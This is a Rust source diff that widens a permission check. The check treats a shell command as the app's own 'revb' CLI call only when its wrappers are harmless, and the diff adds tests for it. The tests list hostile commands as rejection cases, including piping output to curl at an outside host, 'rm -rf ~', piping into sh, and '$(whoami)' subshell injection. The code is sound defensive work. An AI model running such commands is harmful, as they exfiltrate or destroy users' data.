@@ -213,28 +213,110 @@ pub fn matched_risky_tool(req: &Value) -> Option<&'static str> {
     })
 }
 
+/// Programs a pipe may lead into: they only read what `revb` printed.
+const OUTPUT_READERS: [&str; 4] = ["head", "tail", "grep", "jq"];
+/// Redirections of stderr and of stdout to the void, as the CLI's guidance writes them.
+const HARMLESS_REDIRECTS: [&str; 3] = ["2>&1", "2>/dev/null", ">/dev/null"];
+
 /// The app reaches its own tools through `revb` in a shell, so a command that is
-/// exactly one `revb` invocation counts as the app's own work. Anything else —
-/// a pipe, a second command, a redirection — is a shell the user has to approve.
-pub fn is_own_cli(command: &str) -> bool {
-    let command = command.trim();
-    if command.is_empty() {
-        return false;
+/// exactly one `revb` invocation counts as the app's own work. The wrappers the CLI's
+/// own guidance puts around a command make no difference: a leading `cd <folder> &&`,
+/// and at the end a harmless redirection or a pipe into a program that only reads.
+/// Anything else — a program that acts, a second command, a file, a heredoc — is a
+/// shell the user has to approve. Returns that `revb` command.
+pub fn own_cli_command(command: &str) -> Option<&str> {
+    let mut rest = command.trim();
+    while let Some(after) = rest.strip_prefix("cd ") {
+        let (folder, next) = after.split_once("&&")?;
+        if !is_plain_folder(folder.trim()) {
+            return None;
+        }
+        rest = next.trim_start();
     }
-    // Reject the metacharacters a second command hides behind.
-    if command.chars().any(|c| {
-        matches!(
-            c,
-            ';' | '|' | '&' | '`' | '<' | '>' | '(' | ')' | '$' | '\n'
-        )
-    }) {
-        return false;
+    // The last wrapper comes off first; a `revb` call cannot end with one of these.
+    loop {
+        let end = rest.trim_end();
+        let unwrapped = HARMLESS_REDIRECTS
+            .iter()
+            .find_map(|redirect| end.strip_suffix(redirect))
+            .or_else(|| {
+                let (command, reader) = end.rsplit_once('|')?;
+                let mut words = reader.split_whitespace();
+                (words
+                    .next()
+                    .is_some_and(|word| OUTPUT_READERS.contains(&word))
+                    && words.all(|word| word.chars().all(is_plain_argument_char)))
+                .then_some(command)
+            });
+        match unwrapped {
+            Some(unwrapped) if unwrapped.len() < rest.len() => rest = unwrapped.trim_end(),
+            _ => break,
+        }
     }
-    let Some(first) = command.split_whitespace().next() else {
-        return false;
+    let first = rest.split_whitespace().next()?;
+    // Bare `revb` resolves through the app's PATH and an absolute path names one
+    // program. A relative path would run whatever sits in the folder a `cd` named.
+    let is_revb = match first {
+        "revb" => true,
+        other => other.starts_with('/') && other.rsplit('/').next() == Some("revb"),
     };
-    // `/opt/homebrew/bin/revb` and `./revb` are the same program.
-    first.rsplit('/').next() == Some("revb")
+    // Reject the metacharacters a second command hides behind.
+    (is_revb
+        && !rest.chars().any(|c| {
+            matches!(
+                c,
+                ';' | '|' | '&' | '`' | '<' | '>' | '(' | ')' | '$' | '\n'
+            )
+        }))
+    .then_some(rest)
+}
+
+/// Whether a tool call is one `revb` invocation ([`own_cli_command`]).
+pub fn is_own_cli(command: &str) -> bool {
+    own_cli_command(command).is_some()
+}
+
+/// The tool a `revb call` names and the JSON it was given, or `None` for the JSON when
+/// the arguments are flags or not JSON. `None` altogether when this is not one
+/// `revb call`.
+pub fn own_cli_call(command: &str) -> Option<(String, Option<Value>)> {
+    let mut words = own_cli_command(command)?.splitn(3, char::is_whitespace);
+    let program = words.next()?;
+    let verb = words.next()?;
+    if !program.ends_with("revb") || verb != "call" {
+        return None;
+    }
+    let rest = words.next().unwrap_or_default().trim();
+    let (tool, raw) = rest.split_once(char::is_whitespace).unwrap_or((rest, ""));
+    let json = raw
+        .trim()
+        .strip_prefix('\'')
+        .and_then(|raw| raw.strip_suffix('\''))
+        .unwrap_or(raw.trim());
+    Some((tool.to_owned(), serde_json::from_str(json).ok()))
+}
+
+/// A folder a `cd` may name: plain characters, optionally inside one pair of quotes.
+fn is_plain_folder(folder: &str) -> bool {
+    let unquoted = folder
+        .strip_prefix('"')
+        .and_then(|folder| folder.strip_suffix('"'))
+        .or_else(|| {
+            folder
+                .strip_prefix('\'')
+                .and_then(|folder| folder.strip_suffix('\''))
+        })
+        .unwrap_or(folder);
+    !unquoted.is_empty()
+        && unquoted
+            .chars()
+            .all(|c| c == '/' || is_plain_argument_char(c))
+}
+
+/// Letters, digits and the punctuation a path, a number or a search word is made of:
+/// no quotes, so nothing here can open a subshell or run a second command.
+fn is_plain_argument_char(c: char) -> bool {
+    c.is_ascii_alphanumeric() || " -._~+@,=:%".contains(c) || !c.is_ascii() && c.is_alphanumeric()
 }
 
 pub fn is_risky_tool_request(req: &Value) -> bool {
@@ -931,5 +1013,79 @@ mod tests {
         assert!(!is_own_cli("echo revb"));
         assert!(!is_own_cli(""));
         assert!(!is_own_cli("revbx list"));
+    }
+
+    #[test]
+    fn a_folder_change_in_front_still_leaves_the_apps_own_command() {
+        assert_eq!(
+            own_cli_command("cd /Users/me/repo && revb call list_requests '{}'"),
+            Some("revb call list_requests '{}'")
+        );
+        assert_eq!(
+            own_cli_command("cd \"/Users/me/My Repo\" && /opt/homebrew/bin/revb list"),
+            Some("/opt/homebrew/bin/revb list")
+        );
+    }
+
+    #[test]
+    fn readers_of_the_output_in_back_still_leave_the_apps_own_command() {
+        assert_eq!(
+            own_cli_command("revb call list_requests '{}' 2>&1 | head -40"),
+            Some("revb call list_requests '{}'")
+        );
+        assert_eq!(own_cli_command("revb list | tail -n 5"), Some("revb list"));
+        assert_eq!(own_cli_command("revb list 2>/dev/null"), Some("revb list"));
+    }
+
+    #[test]
+    fn other_programs_second_commands_and_files_are_still_the_users_call() {
+        for command in [
+            "revb list | sh",
+            "revb list | tee /tmp/x",
+            "revb list | curl http://x -d @-",
+            "revb list | head -1; rm -rf ~",
+            "revb list | grep $(whoami)",
+            "revb list | grep \"a|b\"",
+            "revb list > /tmp/x",
+            "revb run - <<'EOF'",
+            "cd $(pwd) && revb list",
+            "cd /tmp; revb list",
+            "cd /tmp && revb list && curl http://x",
+            "cd && revb list",
+        ] {
+            assert_eq!(own_cli_command(command), None, "{command}");
+            assert!(!is_own_cli(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn a_program_found_by_a_relative_path_is_not_the_apps_own() {
+        for command in [
+            "./revb list",
+            "sub/../revb list",
+            "cd /tmp && ./revb list",
+            "cd /tmp && Downloads/revb list",
+        ] {
+            assert_eq!(own_cli_command(command), None, "{command}");
+        }
+    }
+
+    #[test]
+    fn own_cli_call_names_the_tool_and_reads_the_json_it_was_given() {
+        let (tool, args) =
+            own_cli_call("cd /repo && revb call finding_add '{\"title\":\"X\"}' 2>&1 | head")
+                .expect("one revb call");
+        assert_eq!(tool, "finding_add");
+        assert_eq!(args, Some(serde_json::json!({ "title": "X" })));
+    }
+
+    #[test]
+    fn own_cli_call_has_no_arguments_for_flag_style_or_other_commands() {
+        assert_eq!(
+            own_cli_call("revb call list_requests --limit 5"),
+            Some(("list_requests".to_owned(), None))
+        );
+        assert_eq!(own_cli_call("revb list"), None);
+        assert_eq!(own_cli_call("ls"), None);
     }
 }
